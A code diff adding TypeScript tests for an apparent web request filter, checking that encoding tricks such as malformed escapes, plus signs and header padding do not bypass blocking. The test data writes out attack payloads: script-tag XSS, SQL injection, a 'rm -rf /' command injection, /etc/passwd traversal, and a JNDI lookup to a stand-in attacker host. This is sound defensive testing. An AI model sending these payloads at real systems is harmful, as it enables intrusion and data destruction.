@@ -470,3 +470,41 @@ describe("rule exclusion", () => {
 		expect(result.status).toBe("clean");
 	});
 });
+
+describe("inspection cannot be sidestepped by request encoding", () => {
+	const blocked = async (target: string, headers: Record<string, string> = {}) =>
+		(await inspectManagedRequest(new Request(`https://example.test${target}`, { headers }), policy("block"))).status;
+
+	const attacks = ["/s?q=%3Cscript%3Ealert(1)%3C/script%3E", "/item?id=1%27%20or%201=1--", "/run?a=1;rm%20-rf%20/", "/fetch?file=../../../../etc/passwd"];
+
+	test("the reference requests are blocked as written", async () => {
+		for (const attack of attacks) expect(await blocked(attack), attack).toBe("blocked");
+	});
+
+	test("a malformed escape elsewhere in the query does not switch decoding off", async () => {
+		for (const attack of attacks) {
+			for (const suffix of ["&z=%ff", "&z=%", "&z=%zz", "&z=%c3", "&z=%E0%A4"]) {
+				expect(await blocked(attack + suffix), attack + suffix).toBe("blocked");
+			}
+		}
+	});
+
+	test("a plus sign in the query is read as a space, the way an origin decodes a form", async () => {
+		expect(await blocked("/item?id=1%27+or+1=1--")).toBe("blocked");
+		expect(await blocked("/run?a=1;rm+-rf+/")).toBe("blocked");
+		expect(await blocked("/item?id=1%27+union+select+password+from+users--")).toBe("blocked");
+	});
+
+	test("a plus sign in the path stays a plus sign", async () => {
+		expect(await blocked("/docs/c++/getting+started")).toBe("clean");
+		expect(await blocked("/search?q=c%2B%2B+tutorial")).toBe("clean");
+	});
+
+	test("a payload behind header padding is still inspected", async () => {
+		const jndi = "${jndi:ldap://attacker.test/a}";
+		expect(await blocked("/", { "user-agent": jndi })).toBe("blocked");
+		expect(await blocked("/", { "user-agent": `${"A".repeat(520)} ${jndi}` })).toBe("blocked");
+		expect(await blocked("/", { "user-agent": `${"A".repeat(6_000)} ${jndi}` })).toBe("blocked");
+		expect(await blocked("/", { "user-agent": "A".repeat(6_000) })).toBe("clean");
+	});
+});
